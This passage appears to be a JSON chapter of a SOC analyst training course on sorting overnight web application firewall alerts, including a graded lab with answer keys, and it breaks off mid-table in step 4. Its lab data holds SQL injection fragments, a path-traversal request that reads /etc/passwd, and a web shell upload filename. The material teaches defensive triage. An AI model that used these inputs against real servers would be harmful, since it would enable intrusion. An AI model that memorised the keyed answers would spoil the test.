@@ -1,0 +1,2402 @@
+{
+ "id": "V1-C09",
+ "volume": 1,
+ "n": 9,
+ "tier": "soc101",
+ "week": 6,
+ "title": "Web and Edge: The Big Six, Playbook Four",
+ "tenant": "American Media Networks Corp",
+ "mentor": "Vulnerability Management Governance Analyst",
+ "attack": [
+  "T1190",
+  "T1595",
+  "T1505.003"
+ ],
+ "source": "V1-C09-Web-and-Edge.md",
+ "read": [
+  {
+   "h": "Cold open",
+   "md": "The WAF logged 30 alerts overnight against the media company's news portal. Twenty-two are `sqlmap` and scanner strings sprayed at pages that don't take parameters. Five are exploit attempts for a framework the site doesn't run. Two are probes against an admin path that returned 404. And one, just one, is a request to an upload endpoint that returned **200**, followed forty seconds later by a GET to `/uploads/media_thumb.aspx` that also returned 200. Twenty-nine alerts are weather. One is a web shell being born."
+  },
+  {
+   "h": "Why this matters",
+   "md": "Internet-facing infrastructure is under permanent, automated, indiscriminate attack, which makes web alerts the noisiest class in the queue and the easiest place to rot into close-everything fatigue. The discipline is a short set of separators: enumeration vs exploitation, attempt vs success, and *does this exploit even apply here*. Applied in order, they collapse 30 alerts into the one that matters in about fifteen minutes."
+  },
+  {
+   "h": "Concepts",
+   "md": "**The kill-chain position tells you the stakes.** Scanning/enumeration (T1595) is the weather: universal, constant, blockable, rarely worth a ticket beyond aggregation. Exploitation *attempts* (T1190) matter if the target is plausible. Exploitation *successes* are incidents. Post-exploitation activity (web shells, T1505.003) is a confirmed intrusion. Your first classification move for any web alert: where on this ladder is it?\n\n**Attempt vs success: the response-code discipline.** The WAF sees the request; the *response* decides the verdict. Triangulate three sources: WAF (what was asked), web server access logs (what was answered: status code, bytes returned, duration), and application/host telemetry (what happened after). Heuristics that carry the weight: 4xx to the attack request is usually a dead end; 200/302 with anomalous byte counts deserves the full loop; 500s during an injection burst can mean the injection is *partially* working (the error is the attacker's feedback signal too). And know the WAF's own dialect: \"blocked\" means blocked; \"detected\"/\"monitored\" means *the request went through*: mode matters more than the alert title (lie 1 from T7.1 in WAF form).\n\n**Applicability triage: the cheapest separator.** A Struts exploit fired at a WordPress site, PHP injection against an ASP.NET app, a Windows path-traversal against Linux: not applicable, aggregate-and-block, minutes saved. This requires knowing (or checking: CMDB, tech-stack fingerprint) what the target runs. \"Log4j-shaped events\" get special mention: years on, the internet still sprays JNDI strings at everything; the triage question is never \"is someone trying log4shell\" (yes, always) but \"is anything on this path a vulnerable logger, and did we see the *second-stage* callback?\" Egress from the web tier is the confession: exploitation of a server that *worked* almost always produces outbound connections the server never made before (the egress principle from T3.1, server edition).\n\n**Web shells: the post-exploitation tell.** New file in web root + that file being *requested* + web-server process spawning children (`w3wp.exe → cmd.exe`, `apache2 → bash`) = the ancestry rule from T9.2 applied to servers, and it is near-absolute: web servers have no business birthing shells. This is the one web alert class where you move immediately: evidence protocol (T8.1), escalate, don't watch it grow."
+  },
+  {
+   "h": "Worked example",
+   "md": "The overnight 30, processed:\n\n```\nPASS 1, applicability: 22 scanner-spray alerts vs non-parameterised pages,\n 5 exploits for a framework we don't run → 27 aggregated into one\n \"enumeration weather\" ticket: source IPs → edge blocklist, no further work.\nPASS 2, attempt vs success: 2 admin-path probes → 404, access log confirms\n 146 bytes returned → closed, aggregated.\nPASS 3, the survivor: POST /api/media/upload → 200 (WAF mode: MONITOR, it\n was never blocked). 40s later GET /uploads/media_thumb.aspx → 200, 612 B.\n Sysmon (EID 1): w3wp.exe spawned cmd.exe ×3 in the next 6 min.\n Egress: server → 185.220.x.x:443, first-ever outbound from this host class.\nVERDICT: TP · High · web shell via unrestricted upload. Evidence packet per\n T8.1 (hash the .aspx, preserve, do NOT delete), escalate to IR with the\n timeline. Tuning note: upload endpoint must move WAF rule to BLOCK mode.\n```"
+  },
+  {
+   "h": "Common failure modes",
+   "md": "1. Triaging web alerts one-by-one instead of pass-based (applicability → outcome → survivors): the fatigue path.\n2. Reading WAF \"detected\" as \"blocked\".\n3. Verdicting on the request without the response code and byte count.\n4. Missing the egress check: the server's first-ever outbound is the loudest quiet signal in web triage.\n5. Deleting a web shell on discovery (destroys evidence, tips the attacker, and the upload path is still open)."
+  },
+  {
+   "h": "Detection corner",
+   "md": "A detection team would keep rules like these: `webserver_spawns_shell.yml` (the near-absolute), `webroot_scriptfile_created_then_requested.yml` (correlation), `web_tier_first_egress_destination.yml` (statistical) and Suricata upload-anomaly rules."
+  },
+  {
+   "h": "Recap",
+   "md": "- Ladder first: enumeration → attempt → success → post-exploitation; stakes rise per rung.\n- Weather gets aggregated, not individually triaged; applicability is the cheapest separator.\n- The response (code, bytes, aftermath) verdicts what the request only alleges.\n- Web server spawning a shell, or making its first-ever egress: move immediately.\n- WAF mode (block vs monitor) is part of every web verdict."
+  }
+ ],
+ "task": {
+  "title": "Sort thirty overnight WAF alerts and escalate what got through",
+  "obj": "Every one of the 30 overnight alerts has a disposition, the events that need Incident Response have an escalation with a timeline, and the web team has a finding on WAF mode.",
+  "owner": "Shift Lead",
+  "hrs": 2.0,
+  "skill": "Triaging web application firewall alerts in passes: applicability first, then attempt against success, then the survivors.",
+  "card": {
+   "do": "Search the overnight WAF alerts for American Media Networks to separate the weather from the survivors. Give each survivor a verdict from the request, the server's response and what happened afterwards. Rebuild the timeline of the one that succeeded and write it up.",
+   "read": "Concepts and Worked example in this chapter, then Common failure modes. The evidence is the table of the 30 WAF alerts, the CMDB extract, the IIS and nginx access logs, Sysmon, netflow and the resolver log.",
+   "deliver": "A disposition of all 30 alerts, an escalation packet for Incident Response and a WAF mode finding for the web team."
+  },
+  "subs": [
+   {
+    "code": "WAF-DISP",
+    "name": "Disposition of the 30 WAF alerts",
+    "fmt": "Platform (automatic)"
+   },
+   {
+    "code": "IR-PACKET",
+    "name": "Escalation packet for Incident Response",
+    "fmt": "Platform (automatic)"
+   },
+   {
+    "code": "WAF-MODE",
+    "name": "WAF mode finding for the web team",
+    "fmt": "Platform (automatic)"
+   }
+  ],
+  "krs": [
+   {
+    "t": "The weather is aggregated and the two look-alikes are judged",
+    "steps": [
+     1,
+     2,
+     3
+    ]
+   },
+   {
+    "t": "Each alert with a plausible target has a verdict from all three sources",
+    "steps": [
+     4,
+     5,
+     6
+    ]
+   },
+   {
+    "t": "The successful exploitation is reconstructed, handled as evidence and escalated",
+    "steps": [
+     7,
+     8,
+     9
+    ]
+   },
+   {
+    "t": "The web team has a WAF mode finding they can act on",
+    "steps": [
+     10
+    ]
+   }
+  ],
+  "msg": {
+   "at": 2,
+   "role": "Client IT Manager",
+   "text": "Morning. I have the overnight report in front of me: 30 WAF alerts on the news portal, and every one says 'detected'. I take that to mean the WAF dealt with them. I am in with the editor at 07:00 and need one line from you now. Can you confirm that all 30 were stopped at the edge and nothing got through?",
+   "opt": [
+    "Yes. The WAF detected all 30 at the edge and most are scanner noise, so nothing got through. You can tell the editor that, and I will send the full disposition after triage.",
+    "Not yet. The rules are in monitor mode, so 'detected' means the requests went through. 25 are background scanning. Five need the server's response checked, and I will update you after that.",
+    "No. In monitor mode nothing is blocked, so all 30 attacks reached your servers and succeeded. I am escalating all 30 to Incident Response now and will call you after the meeting."
+   ],
+   "ans": 1,
+   "why": "The chapter's response-code discipline says 'detected' or 'monitored' means the request went through, so you cannot say the WAF stopped anything. It also says the request only alleges and the response decides, so you cannot say all 30 succeeded either. The honest line is what is known now and what is still being checked.",
+   "reasons": [
+    "The client tells the editor nothing got through. If even one of the 30 did, the SOC has put a false statement in the client's mouth and has to take it back.",
+    "The client gets a true, bounded line for the meeting and knows a second update is coming. Nothing has to be withdrawn later.",
+    "Reaching a server is not the same as succeeding. Most of the 30 were answered with a 404 or an ordinary page, so this floods Incident Response and alarms the client over weather."
+   ],
+   "ref": "Concepts"
+  }
+ },
+ "lab": {
+  "id": "V1-L9",
+  "title": "Lab 1.9: thirty WAF alerts, three real events",
+  "brief": "You will sort 30 overnight WAF alerts into weather and survivors, give the survivors verdicts, reconstruct the one that succeeded and write the escalation and a WAF mode finding. You finish with a disposition of the 30 alerts and an escalation packet.",
+  "dataset": "Written for the platform, summarising the media-waf-30 bundle described in the chapter",
+  "artifact": "The 30-alert disposition and the escalation packet",
+  "rubric": [
+   [
+    "Weather aggregated correctly",
+    20
+   ],
+   [
+    "Three real events found",
+    40
+   ],
+   [
+    "Reconstruction and evidence",
+    25
+   ],
+   [
+    "WAF mode memo",
+    15
+   ]
+  ],
+  "autofail": "Deleting the web shell, or missing the successful exploitation",
+  "steps": [
+   {
+    "n": 1,
+    "kind": "query",
+    "pts": 12,
+    "t": "Pass 1 and 2. The table has one row for each of the 30 alerts. Type a search that returns every alert that is enumeration or an inapplicable attack and can be closed in one aggregated ticket without per-alert work, and none that needs a look of its own. For reference: the home, about, contact and RSS pages take no parameters and a normal visit to one returns about 41 KB. The servers' not-found page is 146 bytes.",
+    "data": [
+     {
+      "type": "table",
+      "title": "The 30 WAF alerts overnight, one row each (edge-waf-01, 2026-08-05 UTC, all in MONITOR mode)",
+      "h": [
+       "alert",
+       "rule",
+       "method",
+       "path",
+       "src",
+       "status",
+       "bytes"
+      ],
+      "r": [
+       [
+        "WAF-2201",
+        "SCANNER-UA-01",
+        "GET",
+        "/",
+        "192.0.2.14",
+        "200",
+        "41280"
+       ],
+       [
+        "WAF-2202",
+        "SCANNER-UA-01",
+        "GET",
+        "/about",
+        "192.0.2.14",
+        "200",
+        "40912"
+       ],
+       [
+        "WAF-2203",
+        "ADMIN-PROBE-01",
+        "GET",
+        "/admin/login.php, /wp-admin/ (2 requests)",
+        "198.51.100.9",
+        "404",
+        "146"
+       ],
+       [
+        "WAF-2204",
+        "SQLI-GENERIC-02",
+        "GET",
+        "/contact",
+        "198.51.100.21",
+        "200",
+        "40655"
+       ],
+       [
+        "WAF-2205",
+        "STRUTS-OGNL-01",
+        "GET",
+        "/index.action",
+        "198.51.100.33",
+        "404",
+        "146"
+       ],
+       [
+        "WAF-2206",
+        "SCANNER-UA-01",
+        "GET",
+        "/rss",
+        "192.0.2.37",
+        "200",
+        "41507"
+       ],
+       [
+        "WAF-2207",
+        "UPLOAD-SCRIPT-01",
+        "POST",
+        "/api/gallery/upload",
+        "203.0.113.45",
+        "200",
+        "87"
+       ],
+       [
+        "WAF-2208",
+        "SQLI-GENERIC-02",
+        "GET",
+        "/",
+        "198.51.100.21",
+        "200",
+        "41280"
+       ],
+       [
+        "WAF-2209",
+        "STRUTS-OGNL-01",
+        "GET",
+        "/struts2-showcase/",
+        "198.51.100.33",
+        "404",
+        "146"
+       ],
+       [
+        "WAF-2210",
+        "SCANNER-UA-01",
+        "GET",
+        "/contact",
+        "192.0.2.52",
+        "200",
+        "40655"
+       ],
+       [
+        "WAF-2211",
+        "SQLI-GENERIC-02",
+        "GET",
+        "/article?id= (4 requests)",
+        "192.0.2.131",
+        "400",
+        "312"
+       ],
+       [
+        "WAF-2212",
+        "SCANNER-UA-01",
+        "GET",
+        "/",
+        "198.51.100.64",
+        "200",
+        "41280"
+       ],
+       [
+        "WAF-2213",
+        "STRUTS-OGNL-01",
+        "GET",
+        "/index.action",
+        "198.51.100.34",
+        "404",
+        "146"
+       ],
+       [
+        "WAF-2214",
+        "SQLI-GENERIC-02",
+        "GET",
+        "/about",
+        "192.0.2.90",
+        "200",
+        "40912"
+       ],
+       [
+        "WAF-2215",
+        "SCANNER-UA-01",
+        "GET",
+        "/rss",
+        "198.51.100.64",
+        "200",
+        "41507"
+       ],
+       [
+        "WAF-2216",
+        "JNDI-LOOKUP-01",
+        "GET",
+        "/search?q=nba+scores",
+        "192.0.2.88",
+        "200",
+        "8412"
+       ],
+       [
+        "WAF-2217",
+        "SQLI-GENERIC-02",
+        "GET",
+        "/rss",
+        "192.0.2.90",
+        "200",
+        "41507"
+       ],
+       [
+        "WAF-2218",
+        "SCANNER-UA-01",
+        "GET",
+        "/about",
+        "198.51.100.118",
+        "200",
+        "40912"
+       ],
+       [
+        "WAF-2219",
+        "SCANNER-UA-01",
+        "GET",
+        "several URIs (21 requests)",
+        "10.50.9.15",
+        "200, 400, 404",
+        "mixed"
+       ],
+       [
+        "WAF-2220",
+        "SCANNER-UA-01",
+        "GET",
+        "/",
+        "192.0.2.203",
+        "200",
+        "41280"
+       ],
+       [
+        "WAF-2221",
+        "STRUTS-OGNL-01",
+        "GET",
+        "/struts2-showcase/",
+        "198.51.100.150",
+        "404",
+        "146"
+       ],
+       [
+        "WAF-2222",
+        "SQLI-GENERIC-02",
+        "GET",
+        "/contact",
+        "198.51.100.118",
+        "200",
+        "40655"
+       ],
+       [
+        "WAF-2223",
+        "SCANNER-UA-01",
+        "GET",
+        "/contact",
+        "192.0.2.203",
+        "200",
+        "40655"
+       ],
+       [
+        "WAF-2224",
+        "SQLI-GENERIC-02",
+        "POST",
+        "/cms/articles/save",
+        "10.50.4.33",
+        "200",
+        "2311"
+       ],
+       [
+        "WAF-2225",
+        "SQLI-GENERIC-02",
+        "GET",
+        "/",
+        "198.51.100.240",
+        "200",
+        "41280"
+       ],
+       [
+        "WAF-2226",
+        "SCANNER-UA-01",
+        "GET",
+        "/rss",
+        "198.51.100.240",
+        "200",
+        "41507"
+       ],
+       [
+        "WAF-2227",
+        "STRUTS-OGNL-01",
+        "GET",
+        "/index.action",
+        "198.51.100.150",
+        "404",
+        "146"
+       ],
+       [
+        "WAF-2228",
+        "SQLI-GENERIC-02",
+        "GET",
+        "/about",
+        "192.0.2.37",
+        "200",
+        "40912"
+       ],
+       [
+        "WAF-2229",
+        "SCANNER-UA-01",
+        "GET",
+        "/",
+        "192.0.2.52",
+        "200",
+        "41280"
+       ],
+       [
+        "WAF-2230",
+        "SQLI-GENERIC-02",
+        "GET",
+        "/contact",
+        "192.0.2.14",
+        "200",
+        "40655"
+       ]
+      ]
+     },
+     {
+      "type": "text",
+      "title": "CMDB extract",
+      "md": "AMN-WEB-01: Windows Server, IIS, ASP.NET news portal and gallery upload API. AMN-WEB-02: Linux, nginx in front of Tomcat (Java), article search and media search. No Struts, no PHP, no WordPress on either server."
+     }
+    ],
+    "ans": [
+     0,
+     1,
+     2,
+     3,
+     4,
+     5,
+     7,
+     8,
+     9,
+     11,
+     12,
+     13,
+     14,
+     16,
+     17,
+     19,
+     20,
+     21,
+     22,
+     24,
+     25,
+     26,
+     27,
+     28,
+     29
+    ],
+    "model": "rule:STRUTS-OGNL-01 OR rule:ADMIN-PROBE-01 OR path:/ OR path:/about OR path:/contact OR path:/rss",
+    "why": "Twenty-five alerts are weather. Nineteen hit the home, about, contact and RSS pages, which take no input, and got the normal page back. Five target Struts, which neither server runs, and WAF-2203 asked for a PHP page and a WordPress path that neither server has; all six got the 146-byte not-found page. List the sources for the edge blocklist and move on. A shorter search returns the same rows: status:404 OR bytes>40000. WAF-2219 is the tempting one: it has the scanner rule too, but it comes from an internal address, so an edge blocklist does not fit and somebody has to find out whose machine it is. A search on the scanner rule alone lets it in. The other four each have a target that could really be attacked, so they need their own look.",
+    "o": "Done when: your search returns every alert that needs no work of its own, and nothing with a plausible target.",
+    "help": {
+     "why": "Web alerts are the noisiest class in the queue. Sorting out the weather in one pass is what leaves time for the few that matter.",
+     "h1": "Do not start from the rule names. Ask of each kind of row: could this request have worked against this server at all?",
+     "h3": "Build the search a group at a time. Find one kind of row that clearly could not have done anything, write a term that returns it, and run it. Join the next kind with OR. Then read every row returned, column by column, against the server record: a row you cannot clear on every column does not belong in the shared ticket."
+    },
+    "src": [
+     {
+      "k": "read",
+      "sec": "Concepts",
+      "find": "the paragraph on applicability triage"
+     },
+     {
+      "k": "data",
+      "block": 0,
+      "find": "the path, status and bytes columns"
+     },
+     {
+      "k": "data",
+      "block": 1,
+      "find": "what each server runs, and what neither runs"
+     }
+    ],
+    "how": {
+     "work": "At work, an L1 analyst does this at the start of a morning shift, when the overnight WAF queue has to be cut down to the few alerts worth a full look.",
+     "job": "Type a search that returns every alert that can be closed in one shared ticket, and no other.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will type a search that returns the alerts that need no work of their own.\nEach row has a target, an answer and a size, and the asset record says what runs where.\nAt the end the rows your search leaves out are the short list that needs a closer look."
+      },
+      {
+       "k": "where",
+       "x": "`Read first`, above the answer form, lists the places this step's facts are.\nOpened, it gives one line on what to look for in each.\nEvery step has one, so look at it before you answer.",
+       "on": "readfirst"
+      },
+      {
+       "k": "where",
+       "x": "This is the table your search runs over. Its column names are the field names.\nRead `path`, `status` and `bytes` together for a few rows before you type anything.",
+       "on": "data:0"
+      },
+      {
+       "k": "where",
+       "x": "Find the paragraph on applicability triage.\nRead how it tells you to check a target against what is really running there.",
+       "on": "reading:Concepts"
+      },
+      {
+       "k": "example",
+       "x": "Invented table of mail gateway alerts, with fields `verdict`, `size` and `sender`.\n`verdict:spam OR size<200` returns two kinds of row in one search: OR joins groups.\nBrackets keep a group together: `(verdict:spam AND size<200) OR sender:*.example`.\nYou read every row returned before you trust the list."
+      },
+      {
+       "k": "you",
+       "x": "Pick one kind of row you can clear, write a term for it and run it.\nJoin the next kind with OR and run again.\nRead each row returned against `CMDB extract`, and leave out anything you cannot clear on every column."
+      },
+      {
+       "k": "check",
+       "x": "The search earns the step's points only when it returns exactly the rows the key expects: one alert too many or too few earns none. Your first answer is final on every step of this task, so read all the rows before you check it."
+      }
+     ],
+     "try": {
+      "kind": "pick",
+      "q": "Practise on a mail gateway table with fields `verdict`, `size` and `sender`. You want every alert that is spam, and also every alert under 200 bytes whatever its verdict. Which search returns both groups?",
+      "opt": [
+       "verdict:spam OR size<200",
+       "verdict:spam AND size<200",
+       "verdict:spam size<200",
+       "NOT verdict:spam OR size<200"
+      ],
+      "key": 0,
+      "yes": "OR returns a row when either term is true, so both groups come back. AND, and two terms with nothing between them, keep only the rows where both are true.",
+      "no": "Read each option aloud with either or both in place of the joining word. Two terms side by side are joined as if AND stood between them."
+     }
+    }
+   },
+   {
+    "n": 2,
+    "kind": "verdict",
+    "pts": 4,
+    "t": "Triage WAF-2219 and submit your verdict, whether to escalate, and the techniques.",
+    "data": [
+     {
+      "type": "alert",
+      "alert": {
+       "id": "WAF-2219",
+       "title": "Scanner user agent with several injection patterns",
+       "severity": "Medium",
+       "time": "2026-08-05T04:00:05Z",
+       "source": "WAF",
+       "host": "AMN-WEB-01",
+       "user": "-",
+       "tenant": "amn",
+       "fields": {
+        "rule": "SCANNER-UA-01",
+        "waf_mode": "MONITOR",
+        "action": "detected",
+        "requests_in_alert": "21",
+        "source_ip": "10.50.9.15"
+       }
+      }
+     },
+     {
+      "type": "table",
+      "title": "IIS access log, AMN-WEB-01, 04:00 UTC (first 3 of 21)",
+      "h": [
+       "Time",
+       "Source",
+       "Method",
+       "URI",
+       "Status",
+       "Bytes out",
+       "Time taken (ms)"
+      ],
+      "r": [
+       [
+        "04:00:05",
+        "10.50.9.15",
+        "GET",
+        "/articles.aspx?id=1'",
+        "400",
+        "312",
+        "9"
+       ],
+       [
+        "04:00:06",
+        "10.50.9.15",
+        "GET",
+        "/login.aspx?user=admin'--",
+        "400",
+        "312",
+        "10"
+       ],
+       [
+        "04:00:07",
+        "10.50.9.15",
+        "GET",
+        "/uploads/test.aspx",
+        "404",
+        "146",
+        "6"
+       ]
+      ]
+     },
+     {
+      "type": "text",
+      "title": "Change calendar and asset record",
+      "md": "CHG-5521: weekly authenticated vulnerability scan of the public web estate, source 10.50.9.15 (VULN-SCAN-01), Wednesdays 04:00-04:30 UTC, owner Vulnerability Management. Today is Wednesday. No process creation by w3wp.exe and no new outbound destinations from AMN-WEB-01 between 04:00 and 04:30."
+     }
+    ],
+    "tech_opt": [
+     "T1190 Exploit Public-Facing Application",
+     "T1595.002 Vulnerability Scanning",
+     "T1505.003 Web Shell",
+     "T1059.003 Windows Command Shell",
+     "T1110.001 Password Guessing",
+     "T1566.001 Spearphishing Attachment"
+    ],
+    "ans": {
+     "verdict": "BTP",
+     "escalate": false,
+     "techniques": [
+      "T1595.002"
+     ]
+    },
+    "why": "The patterns are real scanning, so the rule was right. The source is the company's own scanner, matches the scheduled change CHG-5521 for this day and time, and the responses are 400s and a 404 with no follow-on activity. It would change if the source were not 10.50.9.15 or the scan ran outside the window.",
+    "o": "Done when: your verdict says whether the rule was right about the activity and whether the activity was expected, and your escalation choice follows from that.",
+    "help": {
+     "why": "The same request pattern can be an attack or approved work. Only the source and the calendar tell them apart, so you check both before you spend an escalation.",
+     "h1": "Read the alert, then each of the other blocks, before you judge what the requests were.",
+     "h3": "Ask three questions in order. Did the activity the rule describes really happen? Read the access log. Who did it? Compare the source with the asset record. Was it expected at this time? Compare the day and time with the change calendar. Then read every line of the record. Real activity that is expected has its own verdict, and it is not the same as the rule being wrong. Tick only the techniques the log lines show."
+    },
+    "src": [
+     {
+      "k": "data",
+      "block": 0,
+      "find": "source_ip and the alert time"
+     },
+     {
+      "k": "data",
+      "block": 2,
+      "find": "every line of the record"
+     },
+     {
+      "k": "read",
+      "sec": "Concepts",
+      "find": "the ladder in the first paragraph: which rung is this"
+     }
+    ],
+    "how": {
+     "work": "At work, an L1 analyst does this whenever scanning comes from inside the network: before judging the requests, they find out whose machine sent them and whether a change covers it.",
+     "job": "Record a verdict, an escalation decision and the techniques for the alert from the internal address.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will triage one alert and record a verdict, an escalation decision and the techniques.\nThree blocks hold the evidence: the alert, a sample of the web log and a record kept by the company."
+      },
+      {
+       "k": "where",
+       "x": "Read every field of the alert: the rule, the mode, the address and the time.\nNote the time, because the other blocks are read against it.",
+       "on": "data:0"
+      },
+      {
+       "k": "where",
+       "x": "Read `Status` and `Bytes out` on each row, then the `URI` column.\nAsk what the server answered, not only what was asked.",
+       "on": "data:1"
+      },
+      {
+       "k": "where",
+       "x": "`Change calendar and asset record` is the company's own note on the system and its schedule.\nCompare each fact in it with the alert, one fact at a time.\nRead every line of it before you go on.",
+       "on": "data:2"
+      },
+      {
+       "k": "example",
+       "x": "Invented: an alert for 9 odd requests to /status.\nRead the log for what was asked and what was answered, then the record for what it says about them.\nWrite three short lines, one for each, before you choose anything."
+      },
+      {
+       "k": "you",
+       "x": "Read the alert, then the log, then the record, in that order.\nWrite one line on each: what was asked, what was answered, what the record says about it.\nPick the verdict those lines support and decide on escalation. For techniques, tick what the events show."
+      },
+      {
+       "k": "check",
+       "x": "The verdict is half the points, the escalation choice a fifth and the techniques the rest. A technique ticked without evidence lowers the technique share just as a missed one does. The step counts as right when the verdict and the escalation choice are both right."
+      }
+     ],
+     "try": {
+      "kind": "verdict",
+      "q": "Facts: rule OBFUSC-ENC-05 matched a long encoded value in a cookie on APP-WEB-04, from 192.0.2.99. The answer was 200 and 5.1 KB, the page's usual size. No new process or destination. The mobile team shipped a release yesterday, and no record says what its cookie holds. Give a verdict and an escalation decision.",
+      "data": {
+       "type": "alert",
+       "alert": {
+        "id": "WAF-6105",
+        "title": "Long encoded value in a cookie",
+        "severity": "Medium",
+        "time": "2026-08-12T03:40:51Z",
+        "source": "",
+        "host": "",
+        "user": "",
+        "tenant": "",
+        "fields": {}
+       }
+      },
+      "key": {
+       "verdict": "IND",
+       "escalate": true
+      },
+      "yes": "Nothing shows harm, but nothing shows the value is the company's own either. Both stories fit the facts, so the verdict is indeterminate, and the mobile team can say what its cookie holds.",
+      "no": "List what the facts prove and what they leave open. Ask whether anything in them says what the value is, and who could say."
+     }
+    }
+   },
+   {
+    "n": 3,
+    "kind": "verdict",
+    "pts": 4,
+    "t": "Triage WAF-2224 and submit your verdict, whether to escalate, and the techniques.",
+    "data": [
+     {
+      "type": "alert",
+      "alert": {
+       "id": "WAF-2224",
+       "title": "SQL keywords in a request body",
+       "severity": "Low",
+       "time": "2026-08-05T05:20:14Z",
+       "source": "WAF",
+       "host": "AMN-WEB-01",
+       "user": "j.park",
+       "tenant": "amn",
+       "fields": {
+        "rule": "SQLI-GENERIC-02",
+        "waf_mode": "MONITOR",
+        "action": "detected",
+        "matched_text": "SELECT name, email FROM users WHERE id = 1 (inside the 'body' field)",
+        "uri": "POST /cms/articles/save",
+        "source_ip": "10.50.4.33"
+       }
+      }
+     },
+     {
+      "type": "table",
+      "title": "IIS access log, AMN-WEB-01, 05:05-05:21 UTC",
+      "h": [
+       "Time",
+       "Source",
+       "Method",
+       "URI",
+       "Status",
+       "Bytes out",
+       "Time taken (ms)"
+      ],
+      "r": [
+       [
+        "05:05:02",
+        "10.50.4.33",
+        "POST",
+        "/cms/articles/save",
+        "200",
+        "2311",
+        "181"
+       ],
+       [
+        "05:12:47",
+        "10.50.4.33",
+        "POST",
+        "/cms/articles/save",
+        "200",
+        "2311",
+        "190"
+       ],
+       [
+        "05:20:14",
+        "10.50.4.33",
+        "POST",
+        "/cms/articles/save",
+        "200",
+        "2311",
+        "188"
+       ]
+      ]
+     },
+     {
+      "type": "text",
+      "title": "CMS audit",
+      "md": "Signed in through SSO at 04:58 as j.park (Features desk) from 10.50.4.33, a newsroom workstation. Article 48213, \"When a quote becomes a query: how SQL injection works\", status Draft, saved three times. No process creation by w3wp.exe and no new outbound destinations from AMN-WEB-01 in the window."
+     }
+    ],
+    "tech_opt": [
+     "T1190 Exploit Public-Facing Application",
+     "T1595.002 Vulnerability Scanning",
+     "T1505.003 Web Shell",
+     "T1059.003 Windows Command Shell",
+     "T1110.001 Password Guessing",
+     "T1566.001 Spearphishing Attachment"
+    ],
+    "ans": {
+     "verdict": "FP",
+     "escalate": false,
+     "techniques": []
+    },
+    "why": "The words that matched are in the text of an article a signed-in editor is saving from the newsroom network, and every save returned the same normal response. Nothing was attacked. It would change if the request came from outside, or were not a signed-in editor's session.",
+    "o": "Done when: your verdict says whether an attack happened at all, with the evidence for who sent the request and why the rule matched.",
+    "help": {
+     "why": "A content rule matches text, not intent. Checking what the matched text really was stops you raising an incident over ordinary work, or dismissing a real one.",
+     "h1": "Read the matched text and ask where in the request it sat, and who was typing it.",
+     "h3": "Start with the alert's matched_text field: is it in a place an attacker would put it, or is it content? Then identify the sender from the CMS audit: session, sign-in, network. Compare the three responses in the access log with each other. Last, read every line of the audit. If the thing the rule describes did not happen, that is a different verdict from real activity that was allowed. Tick a technique only if the evidence shows it being used."
+    },
+    "src": [
+     {
+      "k": "data",
+      "block": 0,
+      "find": "the whole alert"
+     },
+     {
+      "k": "data",
+      "block": 2,
+      "find": "every line of the audit"
+     },
+     {
+      "k": "data",
+      "block": 1,
+      "find": "status, bytes and time taken across the three saves"
+     }
+    ],
+    "how": {
+     "work": "At work, an L1 analyst does this when a content rule fires on a request from a signed-in member of staff: they read what the matched text was before treating it as an attack.",
+     "job": "Record a verdict, an escalation decision and the techniques for the alert on the content system.",
+     "cards": [
+      {
+       "k": "do",
+       "x": "You will triage a low-severity alert whose rule matched text inside a request.\nYou decide whether anything was attacked, and who sent the request.\nThree blocks hold the evidence: the alert, the log and a record of what the content system saw."
+      },
+      {
+       "k": "where",
+       "x": "In the alert, read `matched_text`, `uri` and `source_ip` together.\nNote where in the request the matched text sits.",
+       "on": "data:0"
+      },
+      {
+       "k": "where",
+       "x": "The audit block is the content system's own record of the session.\nCompare each fact in it with the alert's address and time.\nRead every line of it before you go on.",
+       "on": "data:2"
+      },
+      {
+       "k": "where",
+       "x": "Read `Status`, `Bytes out` and `Time taken (ms)` across all three rows.\nCompare each row with the other two.",
+       "on": "data:1"
+      },
+      {
+       "k": "example",
+       "x": "Invented: a rate rule fires on 300 requests in a minute to /api/ping from one address.\nWrite three short lines: what was asked, what was answered, and what the other records say about it.\nDo that before you choose a verdict."
+      },
+      {
+       "k": "you",
+       "x": "Write the matched text and where it sits in the request, then read the audit for the address and the session.\nCompare the three log rows with each other.\nPick the verdict the evidence supports, decide on escalation, and tick a technique only if the events show one."
+      }
+     ],
+     "try": {
+      "kind": "verdict",
+      "q": "Facts: GET /files/get?name=../../../../etc/passwd on DOCS-WEB-02 from 198.51.100.17. The answer was 200 with 1,946 bytes, where a normal download from this page is 60 KB or more. The first line of the answer begins root:x:0:0. Give a verdict and an escalation decision.",
+      "data": {
+       "type": "alert",
+       "alert": {
+        "id": "WAF-6102",
+        "title": "File path string in a download request",
+        "severity": "High",
+        "time": "2026-08-12T14:03:22Z",
+        "source": "",
+        "host": "",
+        "user": "",
+        "tenant": "",
+        "fields": {}
+       }
+      },
+      "key": {
+       "verdict": "TP",
+       "escalate": true
+      },
+      "yes": "The server answered with the first lines of its own account file, so the string worked and data left the server. A real read of a system file needs someone higher to act.",
+      "no": "Ask what the request asked for and what the answer held. Compare the answer's size with a normal download, then ask whether anything was given away."
+     }
+    }
+   },
+   {
+    "n": 4,
+    "kind": "verdict",
+    "pts": 16,
+    "critical": true,
+    "t": "Triage WAF-2207 through all three sources and submit your verdict, whether to escalate, and the techniques.",
+    "data": [
+     {
+      "type": "alert",
+      "alert": {
+       "id": "WAF-2207",
+       "title": "Server-side script extension in an upload body",
+       "severity": "High",
+       "time": "2026-08-05T01:48:12Z",
+       "source": "WAF",
+       "host": "AMN-WEB-01",
+       "user": "-",
+       "tenant": "amn",
+       "fields": {
+        "rule": "UPLOAD-SCRIPT-01",
+        "waf_mode": "MONITOR",
+        "action": "detected",
+        "uri": "POST /api/gallery/upload",
+        "uploaded_filename": "cover_resize.aspx",
+        "source_ip": "203.0.113.45"
+       }
+      }
+     },
+     {
+      "type": "table",
+      "title": "IIS access log, AMN-WEB-01, 01:48-01:54 UTC",
+      "h": [
+       "Time",
+       "Source",
+       "Method",
+       "URI",
+       "Status",
+       "Bytes out",
+       "Time taken (ms)"
+      ],
+      "r": [
+       [
+        "01:48:12",
+        "203.0.113.45",
+        "POST",
+        "/api/gallery/upload",
+        "200",
+        "87",
+        "412"
+       ],
+       [
+        "01:48:51",
+        "203.0.113.45",
+        "GET",
+        "/uploads/cover_resize.aspx",
+        "200",
